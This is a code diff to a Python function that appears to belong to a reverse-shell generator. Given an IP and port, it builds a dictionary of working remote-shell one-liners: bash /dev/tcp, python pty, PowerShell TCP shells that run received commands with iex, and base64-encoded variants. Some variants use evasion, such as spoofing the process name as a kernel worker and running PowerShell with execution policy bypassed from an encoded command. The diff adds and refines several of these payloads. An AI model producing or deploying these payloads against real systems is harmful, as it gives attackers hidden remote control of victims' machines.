@@ -31,29 +31,21 @@ def _build_payloads(ip: str, port: int) -> dict[str, str]:
     # One valid PowerShell one-liner: ';' between statements, never before an
     # 'else', and backtick-escaped quotes for the inner `cmd /c` calls.
     _CMD_PAYLOAD = (
-        f"$client=New-Object Net.Sockets.TCPClient('{ip}',{port});"
-        "$stream=$client.GetStream();"
-        "$writer=New-Object IO.StreamWriter($stream);"
-        "$writer.AutoFlush=$true;"
-        "$reader=New-Object IO.StreamReader($stream);"
-        "$cwd='C:\\';"
-        "while($client.Connected){"
-            "$writer.Write(\"$cwd> \");"
-            "$cmd=$reader.ReadLine();"
-            "if($cmd -eq 'exit'){break};"
-            "if($cmd -match '^cd\\s+(.+)$'){"
-                "$target=$matches[1].Trim();"
-                "$newpath=cmd /c \"cd /d `\"$cwd`\" && cd `\"$target`\" && cd\";"
-                "if($LASTEXITCODE -eq 0 -and $newpath){$cwd=$newpath.Trim()}"
-                "else{$writer.WriteLine(\"The system cannot find the path specified.\")}"
-            "}else{"
-                "$out=(cmd /c \"cd /d `\"$cwd`\" && $cmd\" 2>&1 | Out-String).Trim();"
-                "$writer.WriteLine($out)"
-            "}"
+        f"$c=[Net.Sockets.TCPClient]::new('{ip}',{port});"
+        "$s=$c.GetStream();"
+        "$w=[IO.StreamWriter]::new($s);$w.AutoFlush=1;"
+        "$r=[IO.StreamReader]::new($s);"
+        "while($c.Connected){"
+            "$w.Write((gl).Path+'> ');"
+            "$l=$r.ReadLine();"
+            "if(!$l -or $l-eq'exit'){break}"
+            "if($l-match'^cd\\s+(.+)$'){try{sl $matches[1].Trim()}catch{$w.WriteLine($_.Exception.Message)}}"
+            "else{$w.WriteLine((cmd /c \"cd /d `\"$((gl).Path)`\" && $l\" 2>&1|Out-String).TrimEnd())}"
         "};"
-        "$client.Close()"
+        "$c.Close()"
     )
-    _PS_BASE = f"$client=New-Object Net.Sockets.TCPClient('{ip}',{port});$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{{0}};while(($i=$stream.Read($bytes,0,$bytes.Length)) -ne 0){{$data=(New-Object Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1|Out-String);$sendback2=$sendback+'PS '+(pwd).Path+'> ';$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};$client.Close()"
+    _PS_BASE = f"$c=[Net.Sockets.TCPClient]::new('{ip}',{port});$s=$c.GetStream();$b=[byte[]]::new(65536);while(($n=$s.Read($b,0,$b.Length))-ne0){{$d=[text.encoding]::ASCII.GetString($b,0,$n);$r=(iex $d 2>&1|Out-String)+'PS '+(gl).Path+'> ';$e=[text.encoding]::ASCII.GetBytes($r);$s.Write($e,0,$e.Length);$s.Flush()}};$c.Close()"
+    _PS_COMPAT = f"$client=New-Object Net.Sockets.TCPClient('{ip}',{port});$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{{0}};while(($i=$stream.Read($bytes,0,$bytes.Length)) -ne 0){{$data=(New-Object Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1|Out-String);$sendback2=$sendback+'PS '+(pwd).Path+'> ';$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};$client.Close()"
     return {
         "bash":               f'bash -c "bash -i >& /dev/tcp/{ip}/{port} 0>&1"',
         "bash (alt)":         f'bash -i >& /dev/tcp/{ip}/{port} 0>&1',
@@ -61,9 +53,10 @@ def _build_payloads(ip: str, port: int) -> dict[str, str]:
         "procsubst (spoof argv)": f'exec -a [kworker/0:1] bash <(echo {_b64_payload(ip, port)} | base64 -d)',
         "procsubst (sh compat)":  f'bash <(printf %s {_b64_payload(ip, port)} | base64 -d)',
         "python3":            f'python3 -c \'import os,pty,socket;s=socket.socket();s.connect(("{ip}",{port}));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("/bin/bash")\'',
-        "python":             f'python -c \'import os,pty,socket;s=socket.socket();s.connect(("{ip}",{port}));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("/bin/bash")\'',
-        "php":                f'php -r \'$sock=fsockopen("{ip}",{port});exec("/bin/bash -i <&3 >&3 2>&3");\'',
+        "web (bash)":         f'(bash -i >& /dev/tcp/{ip}/{port} 0>&1) &',
+        "web (b64)":          f'printf {base64.b64encode(f"(bash -i >& /dev/tcp/{ip}/{port} 0>&1) &".encode()).decode()}|base64 -d|bash',
         "powershell":         _PS_BASE,
+        "powershell (v2)":    _PS_COMPAT,
         "cmd.exe":            f"powershell -nop -ep bypass -enc {base64.b64encode(_CMD_PAYLOAD.encode('utf-16-le')).decode()}",
     }
 
